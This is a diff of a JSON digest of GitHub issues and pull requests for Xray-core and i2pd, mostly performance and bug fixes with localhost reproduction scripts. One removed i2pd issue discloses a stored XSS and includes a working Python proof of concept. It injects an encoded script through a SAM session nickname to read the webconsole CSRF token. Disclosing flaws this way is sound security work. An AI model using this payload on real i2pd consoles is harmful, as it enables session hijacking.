@@ -1,6 +1,6 @@
 {
- "generated_at": "2026-12-25T01:19:31Z",
- "since": "2026-12-23T01:19:31Z",
+ "generated_at": "2026-12-25T10:30:03Z",
+ "since": "2026-12-23T10:30:03Z",
  "repos": {
   "net4people/bbs": {
    "issues": [
@@ -99,17 +99,6 @@
      "user": "freeacetone",
      "url": "https://github.com/PurpleI2P/i2pd/pull/2720",
      "body": "Если у b33-адреса с офлайн-ключами нет ключа на текущие сутки, зашифрованный LeaseSet остаётся пустым, но всё равно публикуется, и роутер падает (segfault). Теперь такой LeaseSet не публикуется, роутер продолжает работать."
-    },
-    {
-     "number": 2654,
-     "title": "Stored XSS on i2pd webconsole /?page=sam_sessions",
-     "is_pr": false,
-     "state": "closed",
-     "created_at": "2026-11-26T03:45:23Z",
-     "updated_at": "2026-12-23T02:18:34Z",
-     "user": "fishystock",
-     "url": "https://github.com/PurpleI2P/i2pd/issues/2654",
-     "body": "The i2pd webconsole renders SAM session nicknames directly into the page without escaping HTML characters.\nYou can leak the `token` easily from XSS; any consideration into adding a strict CSP to prevent attacks like this too?\n\n### Proof of Concept\n```py\nimport socket\n\nsock = socket.create_connection((\"127.0.0.1\", 7656))\nnick = \"<script>eval(atob('ZmV0Y2goJy8/cGFnZT1jb21tYW5kcycpLnRoZW4oaT0+aS50ZXh0KCkpLnRoZW4oaT0+YWxlcnQoYHhzcywgeW91ciBjc3JmIHRva2VuIGlzICR7aS5zcGxpdCgnPScpWzM5XS5zcGxpdCgnIicpWzBdfWApKQ=='))</script>\"\n\nsock.sendall(b\"HELLO VERSION MIN=3.0 MAX=3.3\\n\")\nprint(sock.recv(4096).decode().strip())\n\nsock.sendall(f\"SESSION CREATE STYLE=STREAM ID=1337 DESTINATION=TRANSIENT inbound.nickname={nick}\\n\".encode())\nprint(sock.recv(4096).decode().strip())\n\nsock.close()\n```\n\n<img width=\"600\" alt=\"image\" src=\"https://github.com/user-attachments/assets/3e88ebef-b15e-40b1-94ee-4113bebcd229\" />"
     }
    ],
    "comments": [
@@ -131,6 +120,61 @@
   "XTLS/Xray-core": {
    "issues": [
     {
+     "number": 7768,
+     "title": "XDRIVE: Remove empty S3 direction directories when session deletion fails",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-25T09:38:35Z",
+     "updated_at": "2026-12-25T09:43:00Z",
+     "user": "svlavr",
+     "url": "https://github.com/XTLS/Xray-core/pull/7768",
+     "body": "Follow-up to #7636 and [the report for v26.12.22](https://github.com/XTLS/Xray-core/issues/7428#issuecomment-7989411032).\n\nThe flat S3 listing can omit the empty direction directories under a session. If the session root DELETE returns HTTP 412 or HTTP 409 with the [DirectoryNotEmpty S3 error code](https://support.huaweicloud.com/intl/en-us/api-obs/obs_04_0115.html), delete the omitted c2s/ and s2c/ directories and retry the same root once. Directory markers returned by LIST are already deleted in the existing child-first order. Ordinary successful cleanup and direct deletion of announcements and WAL objects use the existing request sequence.\n\n"
+    },
+    {
+     "number": 7767,
+     "title": "mKCP transport: Don't let one connection's sending block the listener for all others",
+     "is_pr": true,
+     "state": "closed",
+     "created_at": "2026-12-25T08:08:16Z",
+     "updated_at": "2026-12-25T09:30:23Z",
+     "user": "ranthe21",
+     "url": "https://github.com/XTLS/Xray-core/pull/7767",
+     "body": "We found this while testing XICMP on busy servers, where clients stalled for minutes at a time during peak hours.\n\nThe mKCP listener reads all packets in one goroutine and passes each one to its connection through `conn.Input`. If that connection is busy sending, `Input` has to wait, and so does every other client on the server. Their acks arrive late, so they resend, and that adds even more load.\n\nWith this change, each connection has its own goroutine and a small queue, so the listener never waits for a connection. If a queue is full, the listener drops the packet and the peer sends it again.\n\nI tested this on v26.12.22 with a 2-CPU server and 40 ms delay and 0.5% loss in each direction. One client ran 64 downloads while a second client sent small requests. These are the medians of three runs:\n\n| | Before | After |\n| --- | --- | --- |\n| Second client's request time | 701 ms | 192 ms |\n| Total speed | 285 Mbps | 432 Mbps |\n| Packets dropped by the kernel | 60,797 | 5,191 |\n\nI saw no difference with a single download. I also took goroutine dumps during a test over XICMP with 40 downloads. The listener was waiting for a lock in 51 of 60 dumps before the change, and in none after it.\n\nI also ran the change on the previous release, on ten busy servers that use mKCP over XICMP. The evening before, clients flooded those servers with resends for 229 minutes in total. The next evening, it didn't happen at all.\n\nEach connection now needs one more goroutine and a 128-slot queue, which is at least 5 KB of memory, plus any packets waiting in the queue. In the test above, server CPU use went from about 145% to 155%, while total speed rose by about 50%. The change doesn't help when the server is far over its CPU limit. The existing mKCP tests pass with `-race`.\n\n"
+    },
+    {
+     "number": 7754,
+     "title": "HTTP inbound: Stop reading the response when the client is gone",
+     "is_pr": true,
+     "state": "closed",
+     "created_at": "2026-12-24T13:31:49Z",
+     "updated_at": "2026-12-25T09:24:18Z",
+     "user": "yx64",
+     "url": "https://github.com/XTLS/Xray-core/pull/7754",
+     "body": "经 HTTP 入站访问 `http://` 网址（非 CONNECT）时，如果客户端在响应结束前断开，Xray 不会停下，而是继续从出站读完剩余的响应并丢弃。响应不结束时（例如 HTTP-FLV 直播），会一直在后台拉流，直到源站停止。\n\n### 复现\n\nv26.12.22（`cb0b20ee`）与 v26.11.9 都可复现。\n\n`config.json`：\n\n```json\n{\n  \"inbounds\": [{ \"listen\": \"127.0.0.1\", \"port\": 1080, \"protocol\": \"http\" }],\n  \"outbounds\": [{ \"protocol\": \"freedom\" }]\n}\n```\n\n`origin.py`，一个不结束的分块响应：\n\n```python\nimport http.server, time\n\nclass Handler(http.server.BaseHTTPRequestHandler):\n    protocol_version = \"HTTP/1.1\"\n\n    def do_GET(self):\n        self.send_response(200)\n        self.send_header(\"Transfer-Encoding\", \"chunked\")\n        self.end_headers()\n        start = time.time()\n        try:\n            while True:\n                for _ in range(10):\n                    self.wfile.write(b\"10000\\r\\n\" + b\"x\" * 65536 + b\"\\r\\n\")\n                    time.sleep(0.1)\n                print(f\"{time.time() - start:.0f}s: still sending\", flush=True)\n        except OSError:\n            print(f\"{time.time() - start:.1f}s: connection closed\", flush=True)\n\nhttp.server.ThreadingHTTPServer((\"127.0.0.1\", 8000), Handler).serve_forever()\n```\n\n运行 `xray run -c config.json` 与 `python3 origin.py`，再让 curl 在 3 秒后断开（`--noproxy ''` 避免环境变量 `no_proxy` 让 curl 绕过代理）：\n\n```\ncurl -m 3 -o /dev/null --noproxy '' -x http://127.0.0.1:1080 http://127.0.0.1:8000/\n```\n\n- 改动前：curl 退出后，`origin.py` 仍一直输出 `still sending`。\n- 改动后：输出几行 `still sending` 后，以 `3.2s: connection closed` 结束。（两种情况下 curl 都是超时退出，退出码 28，属正常。）\n- 给 curl 加 `-p` 改走 CONNECT，改动前后都会立即停止。\n\n### 影响范围\n\n- 只涉及明文 `http://` 目标的 HTTP 代理请求，由 HTTP 入站或 SOCKS / mixed 入站接收都一样。CONNECT（包括 HTTPS）、SOCKS 协议的请求和 TUN 不受影响。\n- 分块响应都会触发，例如 SRS 的 HTTP-FLV 直播。带 `Content-Length` 的 HTTP/1.1 响应只在源站没有回 `Connection: close` 时触发；nginx、Apache 等会照请求回这个头，所以普通文件下载一般不受影响。两者都没有、靠断开连接表示结束的响应不受影响。\n- 触发后，整条代理链路继续消耗流量，每断开一次就多一条。`connIdle` 不起作用，因为一直有数据。用 SRS 的 6 Mbps HTTP-FLV 流经 VLESS + REALITY 实测，v26.11.9 的客户端在 curl 退出后的 45 秒内又从服务端收到 34 MB，没有停下。\n\n### 原因\n\n`handlePlainHTTP` 用 `http.ReadResponse` 解析响应。对照 Go 1.27.5 源码，剩余正文是在关闭 `Body` 时被读完的：\n\n- [`(*body).Close`](https://github.com/golang/go/blob/go1.27.5/src/net/http/transfer.go#L1003-L1047) 会先把剩余正文读完，对响应来说只有两种情况不读：已经读到末尾，或者响应不分块且连接即将关闭。\n- 写正文失败时，`response.Write` 在返回之前就会关闭 `Body`（[`writeBody`](https://github.com/golang/go/blob/go1.27.5/src/net/http/transfer.go#L346-L356) 的 defer）；写响应头就失败时，则由 `defer response.Body.Close()` 关闭。两处都会一直读下去，`responseDone` 不返回，后面的 `common.Interrupt(link.Reader)` 就执行不到。\n\n**不是 Go 的 bug**：`body` 的注释写明 `Close` 会确保正文已读完；这样做之后，同一条连接才能接着读下一个响应。`http.Client` 不会一直读，是因为 [`Transport`](https://github.com/golang/go/blob/go1.27.5/src/net/http/transport.go#L2422-L2454) 自己处理提前关闭，最多再读 256 KiB 或 50 ms。这里每个请求都新建到源站的连接，从不复用，读完没有意义。\n\n### 改动\n\n用 `io.NopCloser` 包住 `Body`，写失败后直接走到原有的 `Interrupt`。\n\n- 只删掉 `defer response.Body.Close()` 不够：`response.Write` 自己也会关闭 `Body`，写正文时断开仍会读完（已用测试确认）。\n- 正常结束的响应行为不变：此时已读到末尾，`Close` 本来就不做事。自测对比了 636 种响应、方法与分段的组合，发给客户端的内容与返回的错误都一致。\n\n回归测试，不带本改动时三个用例都失败：\n\n```\ngo test ./proxy/http/ -run TestPlainHTTPStopsWhenClientIsGone\n```\n\nCONTRIBUTING 要求修复关联 issue；为免一件事占用两条，这里没有另开，复现与影响都写在上面，需要的话我再补。如果不打算采用这种改法，可以直接关闭本 PR。\n\n*AI-assisted (Claude); the outputs above were measured, not estimated.*\n"
+    },
+    {
+     "number": 7765,
+     "title": "XHTTP client: Limit packet-up uploads without a response",
+     "is_pr": true,
+     "state": "closed",
+     "created_at": "2026-12-24T22:43:18Z",
+     "updated_at": "2026-12-25T08:52:09Z",
+     "user": "xqs233",
+     "url": "https://github.com/XTLS/Xray-core/pull/7765",
+     "body": "Fixes #7764\n\nIn `packet-up`, the client sends the next POST without waiting for responses. This mode is needed behind proxies that read the whole request before forwarding it, such as nginx by default, and behind CDNs without streaming uploads. If the destination behind the server reads slowly, for example during a large upload, both the client and the server keep buffering.\n\nThis change allows at most `scMaxBufferedPosts` (30 by default) POSTs without a response per XHTTP session.\n\nThis only covers the client. The server still does not limit memory by itself.\n\nSimulated upload with default settings, the destination does not read, the server is limited to 512 MB:\n\n| | v26.12.22 | this PR |\n|---|---|---|\n| Server RSS after 10 s | 350 MB, growing | 91 MB, stable |\n| Client RSS after 10 s | 327 MB, growing | 63 MB, stable |\n| Server after 16 s | killed (out of memory) | running |\n\nUpload speed with simulated RTT:\n\n| RTT | POST size | v26.12.22 | this PR |\n|---|---|---|---|\n| 0 ms | 1 MB | 32.7 MB/s | 32.7 MB/s |\n| 200 ms | 1 MB | 4.87 MB/s | 4.87 MB/s |\n| 1500 ms | 1 MB | 0.62 MB/s | 0.62 MB/s |\n| 600 ms | 16 KB | 0.27 MB/s | 0.27 MB/s |\n| 1500 ms | 16 KB | 0.27 MB/s | 0.17 MB/s |\n\nThe last row is the trade-off: small posts with a very long RTT. A larger `scMaxBufferedPosts` on the client raises the limit.\n\nThese are local simulations on Linux over HTTP/2, not measurements through a real CDN. Speeds are the median of 3 runs.\n\nRelated to #4100 and #7568.\n\nFound, written and tested with the help of Claude Opus 5.6. I reviewed the change.\n"
+    },
+    {
+     "number": 7510,
+     "title": "vless/inbound: apply handshake read deadline before decryption handshake",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-11-28T07:08:45Z",
+     "updated_at": "2026-12-25T08:38:22Z",
+     "user": "aloneangel45",
+     "url": "https://github.com/XTLS/Xray-core/pull/7510",
+     "body": "Fixes #7508.\n\n### Summary\nIn `proxy/vless/inbound/inbound.go`, `Handler.Process` ran `h.decryption.Handshake(connection, nil)` before looking up the level-0 policy and calling `connection.SetReadDeadline(time.Now().Add(sessionPolicy.Timeouts.Handshake))`.\n\nBecause `Handshake` blocks on `io.ReadFull`, a peer opening a connection to a VLESS inbound with `decryption` configured and sending fewer bytes than the handshake expects held the connection and goroutine open indefinitely, bypassing `policy.levels.0.handshake`.\n\n### Changes\n- `proxy/vless/inbound/inbound.go`: moved the level-0 policy lookup and `connection.SetReadDeadline(time.Now().Add(sessionPolicy.Timeouts.Handshake))` ahead of `h.decryption.Handshake`. `CommonConn` embeds `net.Conn`, so the later `connection.SetReadDeadline(time.Time{})` calls after header decoding / fallback continue to clear the deadline as before.\n- `proxy/vless/inbound/inbound_test.go`: added regression tests (`TestProcessSetsHandshakeDeadlineBeforeDecryptionHandshake` and `TestProcessHandshakeTimeoutWithoutDecryption`) verifying that a silent peer times out within the level-0 handshake timeout both with and without VLESS decryption configured.\n\n### Verification\n- `gofmt -l proxy/vless/inbound`\n- `go test -v ./proxy/vless/...`\n- `go vet ./proxy/vless/...`\n"
+    },
+    {
      "number": 7764,
      "title": "XHTTP packet-up: a slow destination makes the server run out of memory during one upload",
      "is_pr": false,
@@ -140,17 +184,6 @@
      "user": "xqs233",
      "url": "https://github.com/XTLS/Xray-core/issues/7764",
      "body": "### Integrity requirements\n\n- [x] I have read all the comments in the issue template and ensured that this issue meet the requirements.\n- [x] I confirm that I have read the documentation, understand the meaning of all the configuration items I wrote, and did not pile up seemingly useful options or default values.\n- [x] I provided the complete config and logs, rather than just providing the truncated parts based on my own judgment.\n- [x] I searched issues and did not find any similar issues.\n- [x] The problem can be successfully reproduced in the latest Release\n\n### Description\n\nIn `packet-up`, one ordinary upload to a destination that reads slowly fills the memory of both the server and the client. With default settings, a server limited to 512 MB was killed after 16 seconds.\n\nThe client sends the next POST without waiting for responses. The server reads the whole body before it waits for a free place in the queue, so `scMaxBufferedPosts` does not limit how much is in memory.\n\nXray v26.12.22, Linux amd64, HTTP/2 on loopback, the destination does not read:\n\n| Time | Server RSS | Client RSS |\n|---|---|---|\n| 3 s | 124 MB | 98 MB |\n| 10 s | 350 MB | 327 MB |\n| 15 s | 511 MB | 492 MB |\n| 16 s | killed (out of memory) | 512 MB |\n\nRelated: #4100, #7568.\n\n### Reproduction Method\n\n1. Start the server and the client with the configs below.\n2. Start a destination that accepts a connection and does not read:\n   ```\n   python3 -c \"import socket,time; s=socket.create_server(('127.0.0.1',19000)); c=s.accept(); time.sleep(600)\"\n   ```\n3. Upload through the client:\n   ```\n   curl --socks5 127.0.0.1:11080 -T /dev/zero http://127.0.0.1:19000/\n   ```\n\n### Client config\n\n<details><pre><code>\n{\n  \"log\": {\n    \"loglevel\": \"debug\",\n    \"dnsLog\": true\n  },\n  \"inbounds\": [\n    {\n      \"listen\": \"127.0.0.1\",\n      \"port\": 11080,\n      \"protocol\": \"socks\"\n    }\n  ],\n  \"outbounds\": [\n    {\n      \"protocol\": \"vless\",\n      \"settings\": {\n        \"address\": \"127.0.0.1\",\n        \"port\": 18443,\n        \"id\": \"5056a429-1363-496e-b59f-00e20113ad88\",\n        \"encryption\": \"none\"\n      },\n      \"streamSettings\": {\n        \"network\": \"xhttp\",\n        \"security\": \"tls\",\n        \"tlsSettings\": {\n          \"pinnedPeerCertSha256\": \"eb09b1a658e40d65d548158e7e30e461acfdc9d8387dad85f7a8369f4261617e\"\n        }\n      }\n    }\n  ]\n}\n</code></pre></details>\n\n### Server config\n\n<details><pre><code>\n{\n  \"log\": {\n    \"loglevel\": \"debug\",\n    \"dnsLog\": true\n  },\n  \"inbounds\": [\n    {\n      \"listen\": \"127.0.0.1\",\n      \"port\": 18443,\n      \"protocol\": \"vless\",\n      \"settings\": {\n        \"clients\": [\n          {\n            \"id\": \"5056a429-1363-496e-b59f-00e20113ad88\"\n          }\n        ],\n        \"decryption\": \"none\"\n      },\n      \"streamSettings\": {\n        \"network\": \"xhttp\",\n        \"security\": \"tls\",\n        \"tlsSettings\": {\n          \"certificates\": [\n            {\n              \"certificate\": [\n                \"-----BEGIN CERTIFICATE-----\",\n                \"MIIBljCCAT2gAwIBAgIQU+Mt+Fabatb0/5DZtoTQkjAKBggqhkjOPQQDAjAmMREw\",\n                \"DwYDVQQKEwhYcmF5IEluYzERMA8GA1UEAxMIWHJheSBJbmMwHhcNMjYxMjI0MjE0\",\n                \"MDA2WhcNMjcwMzI0MjI0MDA2WjAmMREwDwYDVQQKEwhYcmF5IEluYzERMA8GA1UE\",\n                \"AxMIWHJheSBJbmMwWTATBgcqhkjOPQIBBggqhkjOPQMBBwNCAAQmItVpNct/Skxl\",\n                \"DPN4W2yjbeYKQl6qP0JD/25TZBhXUkNAvuNB5LBHlpa4TF1qjA7PvDrtqyMJMrFK\",\n                \"rpx5Ugw4o00wSzAOBgNVHQ8BAf8EBAMCBaAwEwYDVR0lBAwwCgYIKwYBBQUHAwEw\",\n                \"DAYDVR0TAQH/BAIwADAWBgNVHREEDzANggtleGFtcGxlLmNvbTAKBggqhkjOPQQD\",\n                \"AgNHADBEAiBDMbeLpA0UU1bjKwEdtrsqBwCbcBgiR+fttrqSL4xUlAIgUp2mvZn4\",\n                \"Z1eMLUJS/bT1eiGVKa1z6nzG3tc8WCrgb6A=\",\n                \"-----END CERTIFICATE-----\"\n              ],\n              \"key\": [\n                \"-----BEGIN RSA PRIVATE KEY-----\",\n                \"MIGHAgEAMBMGByqGSM49AgEGCCqGSM49AwEHBG0wawIBAQQgFEswkV4PILRM7yT5\",\n                \"bbwz8Wnx/Ch27jY7qCuPVb73uQKhRANCAAQmItVpNct/SkxlDPN4W2yjbeYKQl6q\",\n                \"P0J"
-    },
-    {
-     "number": 7765,
-     "title": "XHTTP client: Limit packet-up uploads without a response",
-     "is_pr": true,
-     "state": "open",
-     "created_at": "2026-12-24T22:43:18Z",
-     "updated_at": "2026-12-24T22:47:32Z",
-     "user": "xqs233",
-     "url": "https://github.com/XTLS/Xray-core/pull/7765",
-     "body": "Fixes #7764\n\nIn `packet-up`, the client sends the next POST without waiting for responses. This mode is needed behind proxies that read the whole request before forwarding it, such as nginx by default, and behind CDNs without streaming uploads. If the destination behind the server reads slowly, for example during a large upload, both the client and the server keep buffering.\n\nThis change allows at most `scMaxBufferedPosts` (30 by default) POSTs without a response per XHTTP session.\n\nThis only covers the client. The server still does not limit memory by itself.\n\nSimulated upload with default settings, the destination does not read, the server is limited to 512 MB:\n\n| | v26.12.22 | this PR |\n|---|---|---|\n| Server RSS after 10 s | 350 MB, growing | 91 MB, stable |\n| Client RSS after 10 s | 327 MB, growing | 63 MB, stable |\n| Server after 16 s | killed (out of memory) | running |\n\nUpload speed with simulated RTT:\n\n| RTT | POST size | v26.12.22 | this PR |\n|---|---|---|---|\n| 0 ms | 1 MB | 32.7 MB/s | 32.7 MB/s |\n| 200 ms | 1 MB | 4.87 MB/s | 4.87 MB/s |\n| 1500 ms | 1 MB | 0.62 MB/s | 0.62 MB/s |\n| 600 ms | 16 KB | 0.27 MB/s | 0.27 MB/s |\n| 1500 ms | 16 KB | 0.27 MB/s | 0.17 MB/s |\n\nThe last row is the trade-off: small posts with a very long RTT. A larger `scMaxBufferedPosts` on the client raises the limit.\n\nThese are local simulations on Linux over HTTP/2, not measurements through a real CDN. Speeds are the median of 3 runs.\n\nRelated to #4100 and #7568.\n\nFound, written and tested with the help of Claude Opus 5.6. I reviewed the change.\n"
     },
     {
      "number": 7763,
@@ -338,17 +371,6 @@
      "user": "anonymously-hidden",
      "url": "https://github.com/XTLS/Xray-core/issues/7757",
      "body": "### Integrity requirements\n\n- [x] I have read all the comments in the issue template and ensured that this issue meet the requirements.\n- [x] I confirm that I have read the documentation, understand the meaning of all the configuration items I wrote, and did not pile up seemingly useful options or default values.\n- [x] I provided the complete config and logs, rather than just providing the truncated parts based on my own judgment.\n- [x] I searched issues and did not find any similar issues.\n- [x] The problem can be successfully reproduced in the latest Release\n\n### Description\n\nA native WebSocket client with periodic PINGs disabled still answers peer PINGs. In v26.12.22 the client inherits gorilla/websocket v1.5.3's one-second deadline for those PONG writes. A brief stall during the underlying socket write can cause the read processing the PING to return a write timeout. Once that write fails, gorilla stores the write error. This case is separate from a timeout waiting for the write mutex and from #7732 (data returned with EOF). It does not establish the cause of any particular 1006 event.\n\n### Reproduction Method\n\nThis report and the standalone test were prepared and verified with AI assistance. The reproducer runs entirely on loopback using the release source (`cb0b20ee`, Go 1.27.0, Windows amd64). It requires no proxy accounts, runtime configuration files, external network services or changes to production code.\n\nSave the complete test below as `transport/internet/websocket/pong_test.go` in a clean checkout of `v26.12.22` and run:\n\n```text\ngo test -race -count=1 -v -run ^TestClientPongAfterBriefWriteStall$ ./transport/internet/websocket\n```\n\nThe wrapper delays the first post-upgrade client write for 1.3 seconds and leaves the underlying deadline intact. The server sends a PING and one binary message, then waits for the matching PONG and client data. Expected: tolerate a brief stall and continue exchanging data. Observed: the read fails while handling the PING. The same timeout reproduced in three consecutive baseline runs. A five-second PONG write budget, consistent with the transport's existing close write budget, passed three runs of the same delay. The tradeoff is a longer wait in the reader when writes are blocked.\n\n### Client config\n\nThe test constructs both endpoints directly. `NewConnection` receives heartbeat period zero. Complete reproducer including all client and server settings:\n\n<details><pre><code>package websocket\n\nimport (\n\t\"context\"\n\t\"fmt\"\n\t\"net\"\n\t\"net/http\"\n\t\"net/http/httptest\"\n\t\"strings\"\n\t\"sync/atomic\"\n\t\"testing\"\n\t\"time\"\n\n\t\"github.com/gorilla/websocket\"\n)\n\n// Stall the first control write after the upgrade. Keep TCP deadlines intact.\ntype delayedPongConn struct {\n\tnet.Conn\n\tstall atomic.Bool\n}\n\nfunc (c *delayedPongConn) Write(p []byte) (int, error) {\n\tif c.stall.Swap(false) {\n\t\ttime.Sleep(1300 * time.Millisecond)\n\t}\n\treturn c.Conn.Write(p)\n}\n\nfunc TestClientPongAfterBriefWriteStall(t *testing.T) {\n\tresult := make(chan error, 1)\n\tserver := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {\n\t\tvar upgrader websocket.Upgrader\n\t\tpeer, err := upgrader.Upgrade(w, r, nil)\n\t\tif err != nil {\n\t\t\tresult &lt;- err\n\t\t\treturn\n\t\t}\n\t\tdefer peer.Close()\n\t\tif err := peer.SetReadDeadline(time.Now().Add(6 * time.Second)); err != nil {\n\t\t\tresult &lt;- err\n\t\t\treturn\n\t\t}\n\t\tvar pong string\n\t\tpeer.SetPongHandler(func(data string) error { pong = data; return nil })\n\t\tif err := peer.WriteControl(websocket.PingMessage, []byte(\"probe\"), time.Now().Add(5*time.Second)); err != nil {\n\t\t\tresult &lt;- err\n\t\t\treturn\n\t\t}\n\t\tif err := peer.WriteMessage(websocket.BinaryMessage, []byte(\"a\")); err != nil {\n\t\t\tresult &lt;- err\n\t\t\treturn\n\t\t}\n\t\t_, data, err := peer.ReadMessage()\n\t\tif err == nil &amp;&amp; (pong != \"probe\" || string(data) != \"b\") {\n\t\t\terr = fmt.Errorf(\"pong = %q, data = %q\", pong, data)\n\t\t}\n\t\tresult &lt;- err\n\t}))\n\tdefer server.Close()\n\tvar transport *delayedPongConn\n\tdialer := websocket.Dialer{Handsha"
-    },
-    {
-     "number": 7754,
-     "title": "HTTP inbound: Stop reading the response when the client is gone",
-     "is_pr": true,
-     "state": "open",
-     "created_at": "2026-12-24T13:31:49Z",
-     "updated_at": "2026-12-24T15:38:40Z",
-     "user": "yx64",
-     "url": "https://github.com/XTLS/Xray-core/pull/7754",
-     "body": "经 HTTP 入站访问 `http://` 网址（非 CONNECT）时，如果客户端在响应结束前断开，Xray 不会停下，而是继续从出站读完剩余的响应并丢弃。响应不结束时（例如 HTTP-FLV 直播），会一直在后台拉流，直到源站停止。\n\n### 复现\n\nv26.12.22（`cb0b20ee`）与 v26.11.9 都可复现。\n\n`config.json`：\n\n```json\n{\n  \"inbounds\": [{ \"listen\": \"127.0.0.1\", \"port\": 1080, \"protocol\": \"http\" }],\n  \"outbounds\": [{ \"protocol\": \"freedom\" }]\n}\n```\n\n`origin.py`，一个不结束的分块响应：\n\n```python\nimport http.server, time\n\nclass Handler(http.server.BaseHTTPRequestHandler):\n    protocol_version = \"HTTP/1.1\"\n\n    def do_GET(self):\n        self.send_response(200)\n        self.send_header(\"Transfer-Encoding\", \"chunked\")\n        self.end_headers()\n        start = time.time()\n        try:\n            while True:\n                for _ in range(10):\n                    self.wfile.write(b\"10000\\r\\n\" + b\"x\" * 65536 + b\"\\r\\n\")\n                    time.sleep(0.1)\n                print(f\"{time.time() - start:.0f}s: still sending\", flush=True)\n        except OSError:\n            print(f\"{time.time() - start:.1f}s: connection closed\", flush=True)\n\nhttp.server.ThreadingHTTPServer((\"127.0.0.1\", 8000), Handler).serve_forever()\n```\n\n运行 `xray run -c config.json` 与 `python3 origin.py`，再让 curl 在 3 秒后断开（`--noproxy ''` 避免环境变量 `no_proxy` 让 curl 绕过代理）：\n\n```\ncurl -m 3 -o /dev/null --noproxy '' -x http://127.0.0.1:1080 http://127.0.0.1:8000/\n```\n\n- 改动前：curl 退出后，`origin.py` 仍一直输出 `still sending`。\n- 改动后：输出几行 `still sending` 后，以 `3.2s: connection closed` 结束。（两种情况下 curl 都是超时退出，退出码 28，属正常。）\n- 给 curl 加 `-p` 改走 CONNECT，改动前后都会立即停止。\n\n### 影响范围\n\n- 只涉及明文 `http://` 目标的 HTTP 代理请求，由 HTTP 入站或 SOCKS / mixed 入站接收都一样。CONNECT（包括 HTTPS）、SOCKS 协议的请求和 TUN 不受影响。\n- 分块响应都会触发，例如 SRS 的 HTTP-FLV 直播。带 `Content-Length` 的 HTTP/1.1 响应只在源站没有回 `Connection: close` 时触发；nginx、Apache 等会照请求回这个头，所以普通文件下载一般不受影响。两者都没有、靠断开连接表示结束的响应不受影响。\n- 触发后，整条代理链路继续消耗流量，每断开一次就多一条。`connIdle` 不起作用，因为一直有数据。用 SRS 的 6 Mbps HTTP-FLV 流经 VLESS + REALITY 实测，v26.11.9 的客户端在播放器退出后的 45 秒内又从服务端收到 34 MB，没有停下。\n\n### 原因\n\n`handlePlainHTTP` 用 `http.ReadResponse` 解析响应。对照 Go 1.27.5 源码，剩余正文是在关闭 `Body` 时被读完的：\n\n- [`(*body).Close`](https://github.com/golang/go/blob/go1.27.5/src/net/http/transfer.go#L1003-L1047) 会先把剩余正文读完，对响应来说只有两种情况不读：已经读到末尾，或者响应不分块且连接即将关闭。\n- 写正文失败时，`response.Write` 在返回之前就会关闭 `Body`（[`writeBody`](https://github.com/golang/go/blob/go1.27.5/src/net/http/transfer.go#L346-L356) 的 defer）；写响应头就失败时，则由 `defer response.Body.Close()` 关闭。两处都会一直读下去，`responseDone` 不返回，后面的 `common.Interrupt(link.Reader)` 就执行不到。\n\n**不是 Go 的 bug**：`body` 的注释写明 `Close` 会确保正文已读完；这样做之后，同一条连接才能接着读下一个响应。`http.Client` 不会一直读，是因为 [`Transport`](https://github.com/golang/go/blob/go1.27.5/src/net/http/transport.go#L2422-L2454) 自己处理提前关闭，最多再读 256 KiB 或 50 ms。这里每个请求都新建到源站的连接，从不复用，读完没有意义。\n\n### 改动\n\n用 `io.NopCloser` 包住 `Body`，写失败后直接走到原有的 `Interrupt`。\n\n- 只删掉 `defer response.Body.Close()` 不够：`response.Write` 自己也会关闭 `Body`，写正文时断开仍会读完（已用测试确认）。\n- 正常结束的响应行为不变：此时已读到末尾，`Close` 本来就不做事。自测对比了 636 种响应、方法与分段的组合，发给客户端的内容与返回的错误都一致。\n\n回归测试，不带本改动时三个用例都失败：\n\n```\ngo test ./proxy/http/ -run TestPlainHTTPStopsWhenClientIsGone\n```\n\nCONTRIBUTING 要求修复关联 issue；为免一件事占用两条，这里没有另开，复现与影响都写在上面，需要的话我再补。如果不打算采用这种改法，可以直接关闭本 PR。\n\n*AI-assisted (Claude); the outputs above were measured, not estimated.*\n"
     },
     {
      "number": 7755,
@@ -602,20 +624,108 @@
      "user": "kmb21y66",
      "url": "https://github.com/XTLS/Xray-core/issues/7428",
      "body": "### 完整性要求\n\n- [x] 我读完了 issue 模板中的所有注释，确保填写符合要求。\n- [x] 我保证阅读了文档，了解所有我编写的配置文件项的含义，而不是大量堆砌看似有用的选项或默认值。\n- [x] 我提供了完整的配置文件和日志，而不是出于自己的判断只给出截取的部分。\n- [x] 我搜索了 issues, 没有发现已提出的类似问题。\n- [x] 问题在 Release 最新的版本上可以成功复现\n\n### 描述\n\n有一些S3兼容存储因先删父目录再删子文件报错412，因为他们不允许删除非空目录，导致垃圾回收一直失败：\n```\n[Warning] transport/internet/xdrive: failed to collect abandoned sessions > transport/internet/xdrive: S3 DELETE answered 412\n```\n相关代码如下：\nhttps://github.com/XTLS/Xray-core/blob/v26.11.9/transport/internet/xdrive/s3.go#L490-L518\n\n\n### 重现方式\n\n逻辑问题，无需重现\n\n### 客户端配置\n\n<details><pre><code>\n{\n  \"tag\": \"xdrive-out\",\n  \"protocol\": \"vless\",\n  \"settings\": {\n    \"address\": \"127.0.0.1\",\n    \"port\": 10000,\n    \"id\": \"xxx\",\n    \"encryption\": \"xxx\"\n  },\n  \"streamSettings\": {\n    \"network\": \"xdrive\",\n    \"security\": \"none\",\n    \"xdriveSettings\": {\n      \"service\": \"s3\",\n      \"remoteFolder\": \"xxx\",\n      \"secrets\": [\n        \"xxx\",\n        \"xxx\"\n      ],\n      \"s3\": {\n        \"endpoint\": \"https://s3.example.com\",\n        \"region\": \"xxx\",\n        \"bucket\": \"xxx\",\n        \"pathStyle\": true\n      }\n    }\n  },\n  \"mux\": {\n    \"enabled\": true\n  }\n}\n</code></pre></details>\n\n### 服务端配置\n\n<details><pre><code>\n        {\n            \"tag\": \"xdrive\",\n            \"listen\": \"127.0.0.1\",\n            \"port\": 10000,\n            \"protocol\": \"vless\",\n            \"settings\": {\n                \"clients\": [\n                    {\n                        \"id\": \"xxx\"\n                    }\n                ],\n                \"decryption\": \"xxx\"\n            },\n            \"streamSettings\": {\n                \"network\": \"xdrive\",\n                \"xdriveSettings\": {\n                    \"service\": \"s3\",\n                    \"remoteFolder\": \"xxx\",\n                    \"secrets\": [\n                        \"xxx\",\n                        \"xxx\"\n                    ],\n                    \"s3\": {\n                        \"endpoint\": \"https://s3.example.com\",\n                        \"region\": \"xxx\",\n                        